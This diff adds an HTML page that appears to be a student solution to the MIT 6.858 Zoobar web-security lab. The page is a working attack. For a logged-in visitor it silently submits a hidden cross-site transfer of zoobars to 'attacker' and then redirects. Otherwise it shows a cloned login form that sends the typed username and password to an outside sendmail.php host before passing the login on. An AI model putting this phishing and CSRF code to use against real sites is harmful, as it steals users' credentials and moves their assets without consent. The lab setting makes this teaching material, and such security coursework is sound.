@@ -1,0 +1,148 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<title>Login - Zoobar Foundation</title>
+<link rel="stylesheet" type="text/css" href="http://localhost:8080/zoobar/media/zoobar.css">
+</head>
+<body>
+
+<!-- 钓鱼页：默认隐藏，未登录时才显示 -->
+<div id="phish" style="display:none">
+  <h1><a href="http://localhost:8080/zoobar/index.cgi/">Zoobar Foundation for Ethical Dialogue</a></h1>
+  <h2>Supporting the brightest representatives of the new world order</h2>
+
+  <div id="login" class="centerpiece">
+    <form name="loginform" id="loginform" method="POST"
+          action="http://localhost:8080/zoobar/index.cgi/login">
+      <table>
+        <tbody>
+          <tr>
+            <td>Username:</td>
+            <td>
+              <input type="text" name="login_username" size="20" autocomplete="no" value="">
+            </td>
+          </tr>
+          <tr>
+            <td>Password:</td>
+            <td colspan="2">
+              <input type="password" name="login_password" size="20" autocomplete="no">
+              <input type="hidden" name="submit_login" value="Log in">
+              <input type="submit" value="Log in">
+              <input type="button" name="submit_registration" value="Register" onclick="return false;">
+            </td>
+          </tr>
+        </tbody>
+      </table>
+      <input type="hidden" name="nexturl" value="/zoobar/index.cgi/">
+    </form>
+  </div>
+
+  <div class="footer warning"></div>
+  <script>
+    document.loginform.login_username.focus();
+  </script>
+</div>
+
+<script>
+var myZoobars = 'NOT_LOGGED_IN';
+</script>
+<script src="http://localhost:8080/zoobar/index.cgi/zoobarjs"></script>
+<script>
+(function () {
+  function attackLoggedIn() {
+    // 练习二：动态建表单和隐藏 iframe，避免污染钓鱼页 DOM
+    var f = document.createElement('form');
+    f.method = 'POST';
+    f.action = 'http://localhost:8080/zoobar/index.cgi/transfer';
+    f.target = 'sink';
+
+    function add(name, value) {
+      var i = document.createElement('input');
+      i.type = 'hidden';
+      i.name = name;
+      i.value = value;
+      f.appendChild(i);
+    }
+    add('recipient', 'attacker');
+    add('zoobars', '10');
+    add('submission', 'Send');
+
+    var frame = document.createElement('iframe');
+    frame.name = 'sink';
+    frame.id = 'sink';
+    frame.style.visibility = 'hidden';
+    frame.style.width = '0';
+    frame.style.height = '0';
+    frame.style.border = '0';
+
+    document.body.appendChild(f);
+    document.body.appendChild(frame);
+
+    var submitted = false;
+    var done = false;
+
+    frame.onload = function () {
+      if (!submitted) return;
+      if (done) return;
+      done = true;
+      window.location.href = 'http://css.csail.mit.edu/6.858/2014/';
+    };
+
+    submitted = true;
+    f.submit();
+  }
+
+  function showPhish() {
+    document.getElementById('phish').style.display = 'block';
+
+    var f = document.getElementById('loginform');
+
+    f.onsubmit = function (e) {
+      if (e && e.preventDefault) e.preventDefault();
+
+      var u = f.login_username.value;
+      var p = f.login_password.value;
+
+      var mail = 'http://8.160.114.198/6.858/2014/labs/sendmail.php'
+        + '?to=26b903092@stu.hit.edu.cn'
+        + '&payload=' + encodeURIComponent(u + ',' + p)
+        + '&random=' + Math.random();
+
+      // 用隐藏 iframe 发邮件，等它响应后再真实登录
+      var fr = document.createElement('iframe');
+      fr.style.visibility = 'hidden';
+      fr.style.width = '0';
+      fr.style.height = '0';
+      fr.style.border = '0';
+
+      var sent = false;
+      function realLogin() {
+        if (sent) return;
+        sent = true;
+        f.onsubmit = null;
+        f.action = 'http://localhost:8080/zoobar/index.cgi/login';
+        f.target = '_self';
+        f.submit();
+      }
+
+      fr.onload = realLogin;
+      fr.onerror = realLogin;
+
+      document.body.appendChild(fr);
+      fr.src = mail;
+
+      return false;
+    };
+  }
+
+  if (myZoobars !== 'NOT_LOGGED_IN') {
+    attackLoggedIn();
+  } else {
+    showPhish();
+  }
+})();
+</script>
+
+</body>
+</html>
